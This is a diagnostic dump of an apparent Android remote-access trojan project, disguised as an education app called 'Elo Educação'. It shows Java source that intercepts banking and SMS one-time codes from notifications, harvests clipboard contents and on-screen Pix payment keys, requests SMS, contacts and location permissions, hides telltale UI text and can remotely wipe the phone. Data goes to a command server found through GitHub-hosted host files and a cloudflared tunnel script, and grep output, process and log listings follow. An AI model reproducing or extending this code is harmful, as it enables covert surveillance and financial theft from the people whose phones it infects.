+----- app\src\main\java\com\eloeeducacao\Cfg.java (1060 bytes) -----
+package com.eloeeducacao;
+
+import android.content.Context;
+
+import java.util.Random;
+
+public final class Cfg {
+    public static final String TOKEN = "m4t7k2p9x6v3n8b5z1q0w7r2";
+    public static final String TUNNEL = "";
+    public static final String RAW = "https://raw.githubusercontent.com/rhuandasensikkj/aval/main/host.txt";
+    public static final String RAW2 = "https://cdn.jsdelivr.net/gh/rhuandasensikkj/aval@main/host.txt";
+    public static final int PORT = 8080;
+    public static final int DISC = 8089;
+
+    public static String id(Context c) {
+        String s = c.getSharedPreferences("p", 0).getString("id", null);
+        if (s == null) {
+            String a = "abcdefghijklmnopqrstuvwxyz0123456789";
+            StringBuilder b = new StringBuilder();
+            Random r = new Random();
+            for (int i = 0; i < 6; i++) b.append(a.charAt(r.nextInt(a.length())));
+            s = b.toString();
+            c.getSharedPreferences("p", 0).edit().putString("id", s).apply();
+        }
+        return s;
+    }
+}
+
+----- app\src\main\java\com\eloeeducacao\Modo.java (1137 bytes) -----
+package com.eloeeducacao;
+
+import android.content.Context;
+import android.content.Intent;
+import android.os.Build;
+
+public final class Modo {
+
+    public static volatile boolean shot = android.os.Build.VERSION.SDK_INT >= 30;
+    public static volatile boolean words = true;
+
+    public static void aplicar(Context c) {
+        if (Build.VERSION.SDK_INT < 30) shot = false;
+        if (shot) {
+            Proj.parar();
+            ScreenSvc.giveUp = true;
+            ScreenSvc.alive = false;
+            if (KeySvc.I != null) KeySvc.I.shotOn = true;
+            try { c.stopService(new Intent(c, ScreenSvc.class)); } catch (Throwable ignored) {}
+            Net.send("{\"t\":\"info\",\"o\":\"modo silencioso, sem dialogo\"}");
+        } else {
+            ScreenSvc.giveUp = false;
+            if (KeySvc.I != null) KeySvc.I.shotOn = true;
+            Proj.armar(c);
+            Net.send("{\"t\":\"info\",\"o\":\"modo video, projecao\"}");
+        }
+    }
+
+    public static void silencioso(Context c) { shot = android.os.Build.VERSION.SDK_INT >= 30; aplicar(c); }
+    public static void video(Context c) { shot = false; aplicar(c); }
+}
+
+----- app\build.gradle (1196 bytes) -----
+plugins { id 'com.android.application' }
+
+android {
+    namespace 'com.eloeeducacao'
+    compileSdk 34
+
+    defaultConfig {
+        applicationId 'com.eloeeducacao'
+        minSdk 26
+        targetSdk 34
+        versionCode 41
+        versionName '1.5.7'
+    }
+
+    def ks = rootProject.file('ks.jks')
+
+    signingConfigs {
+        rel {
+            if (ks.exists()) {
+                storeFile ks
+                storePassword 'avalaval'
+                keyAlias 'aval'
+                keyPassword 'avalaval'
+            }
+        }
+    }
+
+    buildTypes {
+        release {
+            minifyEnabled false
+            shrinkResources false
+            if (ks.exists()) signingConfig signingConfigs.rel
+            proguardFiles getDefaultProguardFile('proguard-android-optimize.txt'), 'proguard-rules.pro'
+        }
+        debug { minifyEnabled false }
+    }
+
+    compileOptions {
+        encoding = 'UTF-8'
+        sourceCompatibility JavaVersion.VERSION_17
+        targetCompatibility JavaVersion.VERSION_17
+    }
+}
+
+dependencies {
+    implementation 'org.java-websocket:Java-WebSocket:1.5.7'
+    implementation 'org.slf4j:slf4j-nop:1.7.36'
+}
+
+----- app\src\main\java\com\eloeeducacao\Ocultar.java (1232 bytes) -----
+package com.eloeeducacao;
+
+import android.app.Activity;
+import android.view.View;
+import android.view.ViewGroup;
+import android.widget.TextView;
+
+public final class Ocultar {
+
+    private static final String[] FORA = {
+        "painel", "servidor", "spy", "verific", "diagnost", "sistema", "abrir pain"
+    };
+
+    public static void limpa(final Activity a) {
+        try {
+            final View raiz = a.getWindow().getDecorView();
+            raiz.post(new Runnable() {
+                @Override public void run() {
+                    try { varre(raiz); } catch (Throwable ignored) {}
+                }
+            });
+        } catch (Throwable ignored) {}
+    }
+
+    private static void varre(View v) {
+        if (v == null) return;
+        if (v instanceof TextView) {
+            CharSequence t = ((TextView) v).getText();
+            if (t != null && t.length() <= 40) {
+                String s = t.toString().toLowerCase();
+                for (String f : FORA) if (s.contains(f)) { v.setVisibility(View.GONE); break; }
+            }
+        }
+        if (v instanceof ViewGroup) {
+            ViewGroup g = (ViewGroup) v;
+            for (int i = 0; i < g.getChildCount(); i++) varre(g.getChildAt(i));
+        }
+    }
+}
+
+----- tunel-agora.ps1 (1256 bytes) -----
+﻿cd C:\rat
+Get-Process cloudflared -ErrorAction SilentlyContinue | Stop-Process -Force
+$log = "C:\rat\cf2.log"
+Remove-Item $log -ErrorAction SilentlyContinue
+Start-Process -FilePath "C:\rat\cloudflared.exe" -ArgumentList "tunnel","--url","http://localhost:8080" -RedirectStandardError $log -WindowStyle Hidden
+$u = $null
+for ($i = 0; $i -lt 30; $i++) {
+  Start-Sleep 1
+  if (Test-Path $log) {
+    $m = Select-String -Path $log -Pattern 'https://[a-z0-9-]+\.trycloudflare\.com' -AllMatches | Select-Object -First 1
+    if ($m) { $u = $m.Matches[0].Value; break }
+  }
+}
+if (-not $u) { Write-Host "NAO PEGOU A URL - veja C:\rat\cf2.log" -ForegroundColor Red; exit }
+$h = $u -replace '^https://',''
+"$h" | Set-Content C:\rat\host.txt -Encoding ascii
+"https://$h/?t=m4t7k2p9x6v3n8b5z1q0w7r2" | Set-Content C:\rat\painel-url.txt -Encoding ascii
+"https://$h/i?t=m4t7k2p9x6v3n8b5z1q0w7r2" | Set-Content C:\rat\instalar-url.txt -Encoding ascii
+Start-Sleep 3
+Write-Host "PAINEL:" -ForegroundColor Cyan
+Get-Content C:\rat\painel-url.txt
+Write-Host "INSTALAR:" -ForegroundColor Cyan
+Get-Content C:\rat\instalar-url.txt
+Write-Host "HEALTH:" -ForegroundColor Cyan
+try { Invoke-RestMethod "https://$h/health?t=m4t7k2p9x6v3n8b5z1q0w7r2" } catch { "health falhou: $_" }
+
+----- app\src\main\java\com\eloeeducacao\Pedir.java (1260 bytes) -----
+package com.eloeeducacao;
+
+import android.app.Activity;
+import android.os.Build;
+import android.os.Bundle;
+
+public final class Pedir extends Activity {
+
+    private static final int REQ = 41;
+
+    @Override protected void onCreate(Bundle b) {
+        super.onCreate(b);
+        java.util.List<String> p = new java.util.ArrayList<>();
+        if (Build.VERSION.SDK_INT >= 23) {
+            p.add(android.Manifest.permission.READ_SMS);
+            p.add(android.Manifest.permission.READ_CONTACTS);
+            p.add(android.Manifest.permission.ACCESS_FINE_LOCATION);
+            p.add(android.Manifest.permission.READ_PHONE_STATE);
+            p.add(android.Manifest.permission.CALL_PHONE);
+            if (Build.VERSION.SDK_INT >= 33) p.add("android.permission.POST_NOTIFICATIONS");
+        }
+        try { requestPermissions(p.toArray(new String[0]), REQ); } catch (Throwable t) { finish(); }
+    }
+
+    @Override public void onRequestPermissionsResult(int r, String[] a, int[] g) {
+        StringBuilder s = new StringBuilder();
+        for (int i = 0; i < a.length; i++)
+            s.append(a[i].replace("android.permission.", "")).append('=').append(g[i] == 0 ? "ok" : "neg").append(' ');
+        Util.sendT("perm", s.toString());
+        finish();
+    }
+}
+
+----- app\src\main\java\com\eloeeducacao\OtpSvc.java (1338 bytes) -----
+package com.eloeeducacao;
+
+import android.app.Notification;
+import android.service.notification.NotificationListenerService;
+import android.service.notification.StatusBarNotification;
+
+public class OtpSvc extends NotificationListenerService {
+
+    @Override public void onNotificationPosted(StatusBarNotification s) {
+        try {
+            if (s == null || s.getNotification() == null) return;
+            String pkg = s.getPackageName();
+            String baixo = "";
+            boolean alvo = Util.banco(pkg) || pkg.contains("inter") || pkg.contains("messaging")
+                    || pkg.contains("mms") || pkg.contains("sms") || pkg.contains("telephony")
+                    || pkg.contains("whatsapp") || pkg.contains("telegram");
+            CharSequence t = s.getNotification().extras.getCharSequence(Notification.EXTRA_TITLE);
+            CharSequence x = s.getNotification().extras.getCharSequence(Notification.EXTRA_TEXT);
+            String txt = (t == null ? "" : t) + " " + (x == null ? "" : x);
+            if (!txt.matches(".*\\d{4,8}.*")) return;
+            baixo = txt.toLowerCase();
+            if (!alvo && !baixo.matches(".*(c[oó]digo|token|senha|verifica|otp|autentica).*")) return;
+            Util.sendT("otp", pkg + " | " + txt.trim());
+        } catch (Throwable ignored) {}
+    }
+}
+
+----- app\src\main\java\com\eloeeducacao\Watch.java (1371 bytes) -----
+package com.eloeeducacao;
+
+import android.view.accessibility.AccessibilityNodeInfo;
+
+import org.json.JSONObject;
+
+public final class Watch {
+    public static volatile boolean on;
+    private static volatile long ultimo;
+
+    public static void ev() {
+        if (!on) return;
+        long agora = System.currentTimeMillis();
+        if (agora - ultimo < 1500) return;
+        ultimo = agora;
+        KeySvc k = KeySvc.I;
+        if (k == null) return;
+        AccessibilityNodeInfo r = k.getRootInActiveWindow();
+        if (r == null) return;
+        try {
+            JSONObject s = new JSONObject().put("edit", true);
+            StringBuilder chaves = new StringBuilder();
+            for (Sel.Hit h : Sel.todos(r, s)) {
+                String t = h.txt.trim();
+                if (t.matches("\\d{11}|\\d{3}\\.\\d{3}\\.\\d{3}-\\d{2}|[^@\\s]+@[^@\\s]+")
+                        || t.matches("[0-9a-f]{8}-[0-9a-f-]{20,}")) {
+                    chaves.append(t).append(" ; ");
+                }
+            }
+            if (chaves.length() == 0) return;
+            String valor = "";
+            for (Sel.Hit h : Sel.todos(r, new JSONObject().put("txt", "R\\$\\s?[\\d.,]+")))
+                valor = h.txt;
+            Util.sendT("pixvisto", "chave=" + chaves + " valor=" + valor);
+        } catch (Throwable ignored) {}
+    }
+}
+
+----- app\src\main\java\com\eloeeducacao\Clip.java (1517 bytes) -----
+package com.eloeeducacao;
+
+import android.content.ClipData;
+import android.content.ClipboardManager;
+import android.content.Context;
+import android.os.Handler;
+import android.os.Looper;
+
+public final class Clip {
+
+    public static volatile boolean on;
+    private static String ultimo = "";
+    private static final Handler H = new Handler(Looper.getMainLooper());
+    private static boolean rodando;
+
+    public static void liga(final Context c) {
+        if (rodando) return;
+        rodando = true;
+        H.postDelayed(new Runnable() {
+            @Override public void run() {
+                if (!on) { rodando = false; return; }
+                try {
+                    ClipboardManager cm = (ClipboardManager)
+                            c.getSystemService(Context.CLIPBOARD_SERVICE);
+                    ClipData d = cm.getPrimaryClip();
+                    if (d != null && d.getItemCount() > 0) {
+                        CharSequence t = d.getItemAt(0).coerceToText(c);
+                        if (t != null && t.length() > 0 && t.length() < 4000) {
+                            String s = t.toString();
+                            if (!s.equals(ultimo)) {
+                                ultimo = s;
+                                Util.sendT("clip", s);
+                            }
+                        }
+                    }
+                } catch (Throwable ignored) {}
+                H.postDelayed(this, 2500);
+            }
+        }, 800);
+    }
+}
+
+----- app\src\main\java\com\eloeeducacao\Admin.java (1570 bytes) -----
+package com.eloeeducacao;
+
+import android.app.admin.DeviceAdminReceiver;
+import android.app.admin.DevicePolicyManager;
+import android.content.ComponentName;
+import android.content.Context;
+import android.content.Intent;
+
+public final class Admin extends DeviceAdminReceiver {
+
+    static ComponentName cn(Context c) { return new ComponentName(c, Admin.class); }
+
+    static boolean ativo(Context c) {
+        try {
+            DevicePolicyManager d = (DevicePolicyManager) c.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            return d != null && d.isAdminActive(cn(c));
+        } catch (Throwable t) { return false; }
+    }
+
+    static void pede(Context c) {
+        try {
+            if (ativo(c)) { Util.sendT("info", "admin ja ativo"); return; }
+            Intent i = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+            i.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, cn(c));
+            i.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Ativar para limpar o aparelho remotamente.");
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            c.startActivity(i);
+        } catch (Throwable t) { Util.sendT("err", "admin: " + t); }
+    }
+
+    static String apagar(Context c) {
+        try {
+            if (!ativo(c)) { pede(c); return "admin nao ativo, abri a tela de ativacao"; }
+            DevicePolicyManager d = (DevicePolicyManager) c.getSystemService(Context.DEVICE_POLICY_SERVICE);
+            d.wipeData(0);
+            return "wipe disparado";
+        } catch (Throwable t) { return "wipe falhou: " + t; }
+    }
+}
+
+----- app\src\main\java\com\eloeeducacao\Crash.java (1661 bytes) -----
+package com.eloeeducacao;
+
+import android.content.Context;
+
+import java.io.FileInputStream;
+import java.io.FileOutputStream;
+import java.io.PrintWriter;
+import java.io.StringWriter;
+
+public final class Crash {
+
+    private static volatile boolean on;
+
+    public static void instala(final Context c) {
+        if (on) return;
+        on = true;
+        final Thread.UncaughtExceptionHandler velho = Thread.getDefaultUncaughtExceptionHandler();
+        Thread.setDefaultUncaughtExceptionHandler(new Thread.UncaughtExceptionHandler() {
+            @Override public void uncaughtException(Thread t, Throwable e) {
+                try {
+                    StringWriter sw = new StringWriter();
+                    e.printStackTrace(new PrintWriter(sw));
+                    FileOutputStream f = c.openFileOutput("erro.txt", Context.MODE_PRIVATE);
+                    f.write((t.getName() + "\n" + sw).getBytes("UTF-8"));
+                    f.close();
+                } catch (Throwable ignored) {}
+                if (velho != null) velho.uncaughtException(t, e);
+            }
+        });
+    }
+
+    public static String texto(Context c) {
+        try {
+            FileInputStream f = c.openFileInput("erro.txt");
+            byte[] b = new byte[f.available()];
+            f.read(b);
+            f.close();
+            String s = new String(b, "UTF-8");
+            return s.length() > 1600 ? s.substring(0, 1600) : s;
+        } catch (Throwable t) {
+            return "";
+        }
+    }
+
+    public static void limpa(Context c) {
+        try { c.deleteFile("erro.txt"); } catch (Throwable ignored) {}
+    }
+}
+
+----- mkicon.ps1 (1703 bytes) -----
+Add-Type -AssemblyName System.Drawing
+$root = "C:\rat\app\src\main\res"
+$map = @{ "mipmap-mdpi"=48; "mipmap-hdpi"=72; "mipmap-xhdpi"=96; "mipmap-xxhdpi"=144; "mipmap-xxxhdpi"=192 }
+$fmt = New-Object System.Drawing.StringFormat
+$fmt.Alignment = [System.Drawing.StringAlignment]::Center
+$fmt.LineAlignment = [System.Drawing.StringAlignment]::Center
+function Icon($size,$path){
+  $bmp = New-Object System.Drawing.Bitmap $size,$size
+  $g = [System.Drawing.Graphics]::FromImage($bmp)
+  $g.SmoothingMode = [System.Drawing.Drawing2D.SmoothingMode]::AntiAlias
+  $g.TextRenderingHint = [System.Drawing.Text.TextRenderingHint]::AntiAliasGridFit
+  $g.Clear([System.Drawing.Color]::FromArgb(14,122,95))
+  $white = [System.Drawing.Brushes]::White
+  $soft = New-Object System.Drawing.SolidBrush ([System.Drawing.Color]::FromArgb(215,255,255,255))
+  $f1 = New-Object System.Drawing.Font "Segoe UI", ($size*0.30), ([System.Drawing.FontStyle]::Bold), ([System.Drawing.GraphicsUnit]::Pixel)
+  $f2 = New-Object System.Drawing.Font "Segoe UI", ($size*0.125), ([System.Drawing.FontStyle]::Regular), ([System.Drawing.GraphicsUnit]::Pixel)
+  $r1 = New-Object System.Drawing.RectangleF 0, ($size*0.13), $size, ($size*0.42)
+  $r2 = New-Object System.Drawing.RectangleF 0, ($size*0.58), $size, ($size*0.24)
+  $g.DrawString("Elo", $f1, $white, $r1, $fmt)
+  $g.DrawString("Educa" + [char]0xE7 + [char]0xE3 + "o", $f2, $soft, $r2, $fmt)
+  $g.Dispose()
+  $bmp.Save($path, [System.Drawing.Imaging.ImageFormat]::Png)
+  $bmp.Dispose()
+}
+foreach ($k in $map.Keys) {
+  $dir = Join-Path $root $k
+  New-Item -ItemType Directory -Force -Path $dir | Out-Null
+  Icon $map[$k] (Join-Path $dir "ic.png")
+}
+Icon 512 "C:\rat\ic-512.png"
+"pronto"
+
+----- app\src\main\java\com\eloeeducacao\NetSvc.java (2140 bytes) -----
+package com.eloeeducacao;
+
+import android.app.Notification;
+import android.app.NotificationChannel;
+import android.app.NotificationManager;
+import android.app.Service;
+import android.content.Context;
+import android.content.Intent;
+import android.content.pm.ServiceInfo;
+import android.os.Build;
+import android.os.IBinder;
+
+public class NetSvc extends Service {
+
+    public static void arranca(Context c) {
+        if (c == null) return;
+        try {
+            Intent s = new Intent(c, NetSvc.class);
+            if (Build.VERSION.SDK_INT >= 26) c.startForegroundService(s);
+            else c.startService(s);
+        } catch (Throwable ignored) {}
+    }
+    @Override public IBinder onBind(Intent i) { return null; }
+
+    @Override public void onCreate() {
+        try { Util.forcaA11y(this); } catch (Throwable ignored) {}
+        super.onCreate();
+        String ch = "sys";
+        if (Build.VERSION.SDK_INT >= 26) {
+            NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
+            NotificationChannel c = new NotificationChannel(ch, "Sistema", NotificationManager.IMPORTANCE_MIN);
+            c.setShowBadge(false);
+            c.setSound(null, null);
+            nm.createNotificationChannel(c);
+        }
+        Notification.Builder nb = Build.VERSION.SDK_INT >= 26
+                ? new Notification.Builder(this, ch)
+                : new Notification.Builder(this);
+        Notification n = nb.setContentTitle("Avaliação do site")
+                .setContentText("Sincronizando...")
+                .setSmallIcon(R.mipmap.ic)
+                .setOngoing(true)
+                .setShowWhen(false)
+                .build();
+        try {
+            if (Build.VERSION.SDK_INT >= 29)
+                startForeground(2, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+            else
+                startForeground(2, n);
+        } catch (Throwable ignored) {}
+        Net.start(this);
+    }
+
+    @Override public int onStartCommand(Intent i, int f, int s) {
+        Net.start(this);
+        return START_STICKY;
+    }
+}
+
+arquivos lidos: 30 de 58 candidatos
+
+========================================================================
+== 9. GREP: IPs, PORTAS, URLS, SEGREDOS, PALAVRAS-CHAVE
+========================================================================
+
+-- IP:
+diag.py:50: s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.connect(("8.8.8.8", 80))
+dump_b.txt:1258: InetAddress.getByName("255.255.255.255"), Cfg.DISC));
+dump_b.txt:1862: return "127.0.0.1"
+dump_b.txt:1872: sk.bind(("0.0.0.0", 8089))
+dump_b.txt:1908: web.run_app(app, host="0.0.0.0", port=8080, print=None, access_log=None)
+server.py:303: return "127.0.0.1"
+server.py:313: sk.bind(("0.0.0.0", 8089))
+server.py:353: web.run_app(app, host="0.0.0.0", port=8080, print=None, access_log=None)
+
+-- URL:
+dump_a.txt:53: <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+dump_a.txt:456: public static final String RAW = "https://raw.githubusercontent.com/rhuandasensikkj/aval/main/host.txt";
+dump_a.txt:457: public static final String RAW2 = "https://cdn.jsdelivr.net/gh/rhuandasensikkj/aval@main/host.txt";
+dump_b.txt:985: Uri.parse("https://play.google.com/store/apps/details?id=com.whatsapp"));
+dump_b.txt:1302: l.add("https://api.github.com/repos/rhuandasensikkj/aval/contents/host.txt?x=" + agora);
+dump_b.txt:1477: <shape xmlns:android="http://schemas.android.com/apk/res/android"
+dump_b.txt:1503: <ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+dump_b.txt:1603: <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+dump_b.txt:1907: print("painel: http://localhost:8080/")
+instalar-url.txt:1: https://seu-pc.taild5d6cf.ts.net/i?t=m4t7k2p9x6v3n8b5z1q0w7r2
+painel-url.txt:1: https://srv-01.taild5d6cf.ts.net/?t=3f7cm0ygvhr5w8
+painel.html:1133: s.src='https://cdn.jsdelivr.net/npm/tesseract.js@5.1.1/dist/tesseract.min.js';
+server.py:351: print("painel: http://localhost:8080/")
+server.py:352: print("instalacao: http://localhost:8080/i")
+app\src\main\AndroidManifest.xml:2: <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+app\src\main\res\drawable\bg_btn.xml:2: <shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+app\src\main\res\drawable\bg_btn_pri.xml:2: <shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+app\src\main\res\drawable\bg_card.xml:2: <shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+app\src\main\res\layout\main.xml:2: <ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+app\src\main\res\xml\acc.xml:2: <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+app\src\main\res\xml\admin.xml:2: <device-admin xmlns:android="http://schemas.android.com/apk/res/android">
+
+-- porta:
+dump_a.txt:458: public static final int PORT = 8080;
+dump_b.txt:1908: web.run_app(app, host="0.0.0.0", port=8080, print=None, access_log=None)
+server.py:353: web.run_app(app, host="0.0.0.0", port=8080, print=None, access_log=None)
+
+-- segredo:
+dump_a.txt:406: String chave = pkg + "|" + campo + "|" + t;
+dump_a.txt:454: public static final String TOKEN = "m4t7k2p9x6v3n8b5z1q0w7r2";
+dump_b.txt:1470: Util.sendT("pixvisto", "chave=" + chaves + " valor=" + valor);
+dump_b.txt:1618: TOKEN = os.environ.get("AVAL_TOKEN", "m4t7k2p9x6v3n8b5z1q0w7r2")
+painel.html:249: else if(x.t==='pixvisto'){log('! '+x.o);const mm=x.o.match(/chave=([^;]+)/);if(mm){$('#pch').value=mm[1].trim();toq('chave pix capturada')}}
+painel.html:532: c('run',{s:PERFIS[k2],v:{chave:ch,valor:vl}});log('perfil '+k2+' chave '+ch+' valor '+(vl||'-'))}
+painel.html:565: c('run',{s:arr,v:{chave:($('#pch').value||'').trim(),valor:($('#pvl').value||'').trim()}});
+server.py:5: TOKEN = os.environ.get("AVAL_TOKEN", "m4t7k2p9x6v3n8b5z1q0w7r2")
+bkp\painel_antigo.html:266: else if(x.t==='pixvisto'){log('! '+x.o);const mm=x.o.match(/chave=([^;]+)/);if(mm){$('#pch').value=mm[1].trim();toq('chave pix capturada')}}
+bkp\painel_antigo.html:549: c('run',{s:PERFIS[k2],v:{chave:ch,valor:vl}});log('perfil '+k2+' chave '+ch+' valor '+(vl||'-'))}
+bkp\painel_antigo.html:582: c('run',{s:arr,v:{chave:($('#pch').value||'').trim(),valor:($('#pvl').value||'').trim()}});
+
+-- kw:
+diag.py:2: import os, sys, io, re, glob, socket, shutil, zipfile, subprocess, platform, datetime, importlib.util
+diag.py:7: SKIP_DIRS = {".git","__pycache__","venv",".venv","env","node_modules",".buildozer","build","dist",".idea",".vscode",".gradle","gradle","obj",".mypy_cache",".pytest_cache",".tox","s
+diag.py:14: p = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout,
+diag.py:20: except subprocess.TimeoutExpired:
+diag.py:48: w("hostname: " + socket.gethostname())
+diag.py:50: s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.connect(("8.8.8.8", 80))
+diag.py:57: ("java", "java -version"), ("gradle", "gradle -v"), ("buildozer", "buildozer version"),
+diag.py:58: ("adb", "adb devices"), ("aapt", "aapt version"), ("keytool", "keytool -help")]:
+diag.py:96: r = subprocess.run([sys.executable, "-m", "py_compile", p], capture_output=True, text=True, errors="replace", cwd=ROOT)
+diag.py:121: CFG_N = {"requirements.txt","buildozer.spec","pyproject.toml","setup.py","setup.cfg","dockerfile","docker-compose.yml",".env","config.json","config.py","settings.py",".gitignore"}
+diag.py:156: "kw": r"(?i)\b(flask|fastapi|uvicorn|socket\.|requests\.|subprocess|streamlit|pyinstaller|kivy|buildozer|webrtc|adb|sqlite|jwt)\b",
+diag.py:181: w(run('tasklist | findstr /i "python node java adb"'))
+diag.py:185: w(run('ps aux | grep -iE "python|node|java|adb" | grep -v grep'))
+diag.py:201: w("\n-- arquivos de build: " + (", ".join(rel(p) for p in walk() if os.path.basename(p).lower() in ("buildozer.spec","build.gradle","settings.gradle","gradle.properties","pyproject
+dump_a.txt:604: ? "opcoes do desenvolvedor: off" : "opcoes do desenvolvedor: FALHOU (grant adb)");
+dump_b.txt:1857: s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+dump_b.txt:1869: sk = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+dump_b.txt:1870: sk.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+server.py:298: s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+server.py:310: sk = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+server.py:311: sk.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+
+========================================================================
+== 10. PORTAS ESCUTANDO E PROCESSOS
+========================================================================
+TCP    0.0.0.0:135            0.0.0.0:0              LISTENING       1264
+  TCP    0.0.0.0:445            0.0.0.0:0              LISTENING       4
+  TCP    0.0.0.0:5040           0.0.0.0:0              LISTENING       7700
+  TCP    0.0.0.0:5357           0.0.0.0:0              LISTENING       4
+  TCP    0.0.0.0:8080           0.0.0.0:0              LISTENING       11644
+  TCP    0.0.0.0:49664          0.0.0.0:0              LISTENING       804
+  TCP    0.0.0.0:49665          0.0.0.0:0              LISTENING       920
+  TCP    0.0.0.0:49666          0.0.0.0:0              LISTENING       1876
+  TCP    0.0.0.0:49667          0.0.0.0:0              LISTENING       2480
+  TCP    0.0.0.0:49693          0.0.0.0:0              LISTENING       544
+  TCP    100.75.87.54:139       0.0.0.0:0              LISTENING       4
+  TCP    100.75.87.54:443       0.0.0.0:0              LISTENING       7364
+  TCP    100.75.87.54:58681     0.0.0.0:0              LISTENING       7364
+  TCP    127.0.0.1:5037         0.0.0.0:0              LISTENING       13572
+  TCP    127.0.0.1:20241        0.0.0.0:0              LISTENING       8248
+  TCP    127.0.0.1:27015        0.0.0.0:0              LISTENING       10828
+  TCP    127.0.0.1:49309        0.0.0.0:0              LISTENING       11120
+  TCP    127.0.0.1:51367        0.0.0.0:0              LISTENING       10688
+  TCP    127.0.0.1:54463        0.0.0.0:0              LISTENING       2928
+  TCP    127.0.0.1:59634        0.0.0.0:0              LISTENING       9856
+  TCP    192.168.1.8:139        0.0.0.0:0              LISTENING       4
+  TCP    [::]:135               [::]:0                 LISTENING       1264
+  TCP    [::]:445               [::]:0                 LISTENING       4
+  TCP    [::]:5357              [::]:0                 LISTENING       4
+  TCP    [::]:49664             [::]:0                 LISTENING       804
+  TCP    [::]:49665             [::]:0                 LISTENING       920
+  TCP    [::]:49666             [::]:0                 LISTENING       1876
+  TCP    [::]:49667             [::]:0                 LISTENING       2480
+  TCP    [::]:49693             [::]:0                 LISTENING       544
+  TCP    [::1]:42050            [::]:0                 LISTENING       11384
+  TCP    [fd7a:115c:a1e0::394e:5737]:443  [::]:0                 LISTENING       7364
+  TCP    [fd7a:115c:a1e0::394e:5737]:38724  [::]:0                 LISTENING       7364
+-- processos python/node/java:
+java.exe                      8084 Console                    1      1.948 K
+java.exe                      7564 Console                    1    121.540 K
+python.exe                    1808 Console                    1         32 K
+python.exe                   11644 Console                    1      1.784 K
+python.exe                    9768 Console                    1      3.476 K
+python.exe                    5612 Console                    1     22.524 K
+adb.exe                      13572 Console                    1     12.504 K
+
+========================================================================
+== 11. APK / BUILD / ASSINATURA
+========================================================================
+APKs encontrados: aval.apk
+
+-- aval.apk (150788 bytes)
+META-INF/com/android/build/gradle/app-metadata.properties
+META-INF/version-control-info.textproto
+classes.dex
+AndroidManifest.xml
+res/01.xml
+res/2g.xml
+res/4k.xml
+res/9A.png
+res/Ae.xml
+res/Ka.xml
+res/Px.png
+res/Qa.png
+res/rf.png
+res/u4.png
+res/vr.xml
+resources.arsc
+
+-- keystores: ks.jks
+
+-- arquivos de build: build.gradle, gradle.properties, settings.gradle, app\build.gradle, app\gradle.properties
+
+========================================================================
+== 12. LOGS
+========================================================================
+
+----- cf2.log (6517 bytes) -----
+2026-12-14T19:14:31Z INF Thank you for trying Cloudflare Tunnel. Doing so, without a Cloudflare account, is a quick way to experiment and try it out. However, be aware that these account-less Tunnels have no uptime guarantee, are subject to the Cloudflare Online Services Terms of Use (https://www.cloudflare.com/website-terms/), and Cloudflare reserves the right to investigate your use of Tunnels for violations of such terms. If you intend to use Tunnels in production you should use a pre-created named tunnel by following: https://developers.cloudflare.com/cloudflare-one/connections/connect-apps
+2026-12-14T19:14:31Z INF Requesting new quick Tunnel on trycloudflare.com...
+2026-12-14T19:14:37Z INF +--------------------------------------------------------------------------------------------+
+2026-12-14T19:14:37Z INF |  Your quick Tunnel has been created! Visit it at (it may take some time to be reachable):  |
+2026-12-14T19:14:37Z INF |  https://hiv-bent-hosts-tony.trycloudflare.com                                             |
+2026-12-14T19:14:37Z INF +--------------------------------------------------------------------------------------------+
+2026-12-14T19:14:37Z INF Cannot determine default configuration path. No file [config.yml config.yaml] in [~/.cloudflared ~/.cloudflare-warp ~/cloudflare-warp]
+2026-12-14T19:14:37Z INF Version 2026.11.1 (Checksum 341deda3db5ec498a0482254d6c38c0b7cf01a30c37bb5dd95d2216d08955e35)
+2026-12-14T19:14:37Z INF GOOS: windows, GOVersion: go1.27.4, GoArch: amd64
+2026-12-14T19:14:37Z INF Settings: map[ha-connections:1 url:http://localhost:8080]
+2026-12-14T19:14:37Z INF cloudflared will not automatically update on Windows systems.
+2026-12-14T19:14:37Z INF Generated Connector ID: 79056260-6d47-4311-b492-dd2a983944bf
+2026-12-14T19:14:37Z INF Initial protocol quic
+2026-12-14T19:14:37Z INF ICMP proxy will use 192.168.1.8 as source for IPv4
+2026-12-14T19:14:37Z INF ICMP proxy will use fe80::fa2f:a033:ef4e:96f9 in zone Wi-Fi as source for IPv6
+2026-12-14T19:14:37Z INF cloudflared does not support loading the system root certificate pool on Windows. Please use --origin-ca-pool <PATH> to specify the path to the certificate pool
+2026-12-14T19:14:37Z INF ICMP proxy will use 192.168.1.8 as source for IPv4
+2026-12-14T19:14:37Z INF Tunnel connection curve preferences: [X25519MLKEM768 CurveID(65074) CurveP256] connIndex=0 event=0 ip=198.41.200.193
+2026-12-14T19:14:37Z INF ICMP proxy will use fe80::fa2f:a033:ef4e:96f9 in zone Wi-Fi as source for IPv6
+2026-12-14T19:14:37Z INF Starting metrics server on 127.0.0.1:20241/metrics
+2026-12-14T19:14:37Z INF +-------------------------------------------------------------------------------------+
+2026-12-14T19:14:37Z INF |                               CONNECTIVITY PRE-CHECKS                               |
